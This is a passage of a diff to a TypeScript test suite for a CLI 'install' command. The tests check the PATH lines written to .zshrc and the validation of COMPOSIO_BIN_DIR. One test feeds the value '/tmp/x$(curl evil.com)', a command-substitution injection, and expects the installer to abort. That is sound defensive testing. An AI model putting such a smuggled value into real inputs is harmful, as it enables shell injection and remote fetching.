           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
 
           const execDir = path.join(os.homedir, '.composio-dist');
           const execFile = path.join(execDir, 'composio');
           const intermediateLink = path.join(os.homedir, '.composio-launcher');
           const localBinDir = path.join(os.homedir, '.local', 'bin');
+
           yield* fs.makeDirectory(execDir, { recursive: true });
           yield* fs.makeDirectory(localBinDir, { recursive: true });
           yield* fs.writeFileString(execFile, '#!/bin/sh\n');
@@ -1310,6 +1424,7 @@ describe('CLI: composio install', () => {
           yield* install();
 
           const contents = yield* fs.readFileString(path.join(os.homedir, '.zshrc'));
+
           expect(contents).toContain('export PATH="$HOME/.local/bin:$PATH"');
         })
       );
@@ -1322,16 +1437,18 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
-
           const localBinDir = path.join(os.homedir, '.local', 'bin');
+
           yield* fs.makeDirectory(localBinDir, { recursive: true });
           yield* fs.writeFileString(path.join(localBinDir, 'composio'), '#!/usr/bin/env python\n');
 
           yield* install();
 
           const contents = yield* fs.readFileString(path.join(os.homedir, '.zshrc'));
+
           expect(contents).toContain(`export PATH="${expectedBinDir}:$PATH"`);
           expect(contents).not.toContain('.local/bin');
         })
@@ -1345,17 +1462,20 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
           stubEnv('COMPOSIO_BIN_DIR', '/custom/bin');
 
           const localBinDir = path.join(os.homedir, '.local', 'bin');
           const localBinComposio = path.join(localBinDir, 'composio');
+
           yield* fs.makeDirectory(localBinDir, { recursive: true });
           yield* fs.writeFileString(localBinComposio, '#!/bin/sh\n');
 
           yield* install();
 
           const contents = yield* fs.readFileString(path.join(os.homedir, '.zshrc'));
+
           expect(contents).toContain('export PATH="/custom/bin:$PATH"');
           expect(contents).not.toContain('.local/bin');
         })
@@ -1368,6 +1488,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] the PATH line targets the real binary directory', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
 
@@ -1375,6 +1496,7 @@ describe('CLI: composio install', () => {
 
           const fs = yield* FileSystem.FileSystem;
           const contents = yield* fs.readFileString(path.join(os.homedir, '.zshrc'));
+
           expect(contents).toContain(`export PATH="${expectedBinDir}:$PATH"`);
         })
       );
@@ -1389,10 +1511,12 @@ describe('CLI: composio install', () => {
           stubEnv('COMPOSIO_BIN_DIR', '/tmp/x$(curl evil.com)');
 
           const error = yield* install().pipe(Effect.flip);
+
           expect(error).toBeInstanceOf(ShellSetupAbortError);
 
           const lines = yield* MockConsole.getLines();
           const output = lines.join('\n');
+
           expect(output).toContain('Resolved bin directory');
           expect(output).toContain('unsafe characters');
           expect(output).toContain('Aborted');
@@ -1409,9 +1533,11 @@ describe('CLI: composio install', () => {
           stubEnv('COMPOSIO_BIN_DIR', './bin');
 
           const error = yield* install().pipe(Effect.flip);
+
           expect(error).toBeInstanceOf(ShellSetupAbortError);
 
           const output = (yield* MockConsole.getLines()).join('\n');
+
           expect(output).toContain('must be an absolute path');
           expect(output).toContain('Aborted');
         })
@@ -1427,9 +1553,11 @@ describe('CLI: composio install', () => {
           stubEnv('COMPOSIO_BIN_DIR', '/custom/bin:/tmp/extra');
 
           const error = yield* install().pipe(Effect.flip);
+
           expect(error).toBeInstanceOf(ShellSetupAbortError);
 
           const output = (yield* MockConsole.getLines()).join('\n');
+
           expect(output).toContain('Resolved bin directory');
           expect(output).toContain('unsafe characters');
           expect(output).toContain('Aborted');
@@ -1444,11 +1572,13 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
 
           yield* install();
 
           const contents = yield* fs.readFileString(path.join(os.homedir, '.zshrc'));
+
           expect(contents).toContain(`export PATH="/opt/o'brien/bin:$PATH"`);
         })
       );
@@ -1462,9 +1592,11 @@ describe('CLI: composio install', () => {
           stubEnv('SHELL', '/bin/zsh');
 
           const error = yield* install().pipe(Effect.flip);
+
           expect(error).toBeInstanceOf(ShellSetupAbortError);
 
           const output = (yield* MockConsole.getLines()).join('\n');
+
           expect(output).toContain('Resolved bin directory');
           expect(output).not.toContain('COMPOSIO_BIN_DIR contains');
           expect(output).toContain('Aborted');
